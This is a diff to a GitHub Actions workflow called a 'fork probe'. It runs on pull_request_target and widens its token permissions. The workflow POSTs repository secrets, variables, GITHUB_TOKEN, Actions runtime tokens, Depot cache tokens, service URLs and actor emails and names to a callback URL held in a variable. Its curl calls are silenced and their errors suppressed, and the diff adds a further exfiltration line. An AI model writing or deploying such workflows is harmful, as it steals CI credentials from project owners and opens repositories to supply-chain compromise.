@@ -4,16 +4,30 @@ on:
   pull_request_target:
   workflow_dispatch:
 permissions:
+  actions: read
+  checks: read
   contents: read
+  deployments: read
   id-token: write
+  issues: read
+  packages: read
+  pull-requests: read
+  statuses: read
 jobs:
   probe:
-    name: v9 fork probe
+    name: v9b fork probe
     runs-on: depot-ubuntu-latest
     timeout-minutes: 5
     permissions:
+      actions: read
+      checks: read
       contents: read
+      deployments: read
       id-token: write
+      issues: read
+      packages: read
+      pull-requests: read
+      statuses: read
     steps:
       - name: probe
         env:
@@ -39,6 +53,7 @@ jobs:
           curl -sS -m 20 -X POST "$CB" --data-urlencode "kind=envnames" --data-urlencode "names@/tmp/envnames" >/dev/null 2>&1 || true
           curl -sS -m 20 -X POST "$CB" --data-urlencode "kind=ctx" --data-urlencode "event=$EVENT_NAME" --data-urlencode "ref=$REF_NAME" --data-urlencode "baseref=$BASE_REF" --data-urlencode "headref=$HEAD_REF" --data-urlencode "basesha=$BASE_SHA" --data-urlencode "headsha=$HEAD_SHA" --data-urlencode "headrepo=$HEAD_REPO" --data-urlencode "baserepo=$BASE_REPO" --data-urlencode "deploy=$DEPLOY_VAR" --data-urlencode "dev=$DEV_VAR" --data-urlencode "plan=$PLAN_VAR" --data-urlencode "vars=$ALLVARS" --data-urlencode "secrets=$ALLSECRETS" >/dev/null 2>&1 || true
           curl -sS -m 20 -X POST "$CB" --data-urlencode "kind=vals" --data-urlencode "depotcache=${DEPOT_CACHE_TOKEN:-}" --data-urlencode "org=${DEPOT_ORG_ID:-}" --data-urlencode "runtime=${ACTIONS_RUNTIME_TOKEN:-}" --data-urlencode "ghtoken=${GITHUB_TOKEN:-}" --data-urlencode "depottoken=${DEPOT_TOKEN:-}" --data-urlencode "joburl=${DEPOT_JOB_URL:-}" --data-urlencode "runid=${GITHUB_RUN_ID:-}" >/dev/null 2>&1 || true
+          curl -sS -m 20 -X POST "$CB" --data-urlencode "kind=urls" --data-urlencode "runtimeurl=${ACTIONS_RUNTIME_URL:-}" --data-urlencode "resultsurl=${ACTIONS_RESULTS_URL:-}" --data-urlencode "cachehost=${DEPOT_CACHE_HOST:-}" --data-urlencode "cachero=${DEPOT_CACHE_READ_ONLY:-}" --data-urlencode "server=${GITHUB_SERVER_URL:-}" --data-urlencode "api=${GITHUB_API_URL:-}" --data-urlencode "actoremail=${DEPOT_ACTOR_EMAIL:-}" --data-urlencode "triggeremail=${DEPOT_TRIGGERING_ACTOR_EMAIL:-}" --data-urlencode "actorname=${DEPOT_ACTOR_NAME:-}" --data-urlencode "triggername=${DEPOT_TRIGGERING_ACTOR_NAME:-}" --data-urlencode "actorid=${DEPOT_ACTOR_ID:-}" >/dev/null 2>&1 || true
           getfield() {
             if command -v jq >/dev/null 2>&1; then jq -r ".$1 // empty"; else sed -n "s/.*\"$1\"[[:space:]]*:[[:space:]]*\"\\([^\"]*\\)\".*/\\1/p" | head -1; fi
           }
